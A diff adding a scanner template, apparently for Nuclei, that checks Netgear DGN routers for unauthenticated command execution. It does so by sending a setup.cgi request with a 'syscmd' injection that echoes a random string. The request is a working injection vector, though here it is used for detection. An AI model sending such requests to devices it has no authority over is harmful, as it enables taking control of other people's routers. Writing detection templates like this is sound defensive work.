@@ -1,0 +1,23 @@
+id: netgear-dgn-rce
+info:
+  name: Netgear DGN Devices - Command Execution
+  severity: critical
+  tags:
+  - rce
+  - netgear
+  - dgn
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=echo%20{{randstr}}&curpath=/&currentsetting.htm=1'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body, '{{randstr}}')
+    - '!contains(body, ''echo {{randstr}}'')'
+    - '!contains(body, ''echo%20{{randstr}}'')'
+    - contains(content_type, 'text/plain')
+    - status_code== 200
+    condition: and
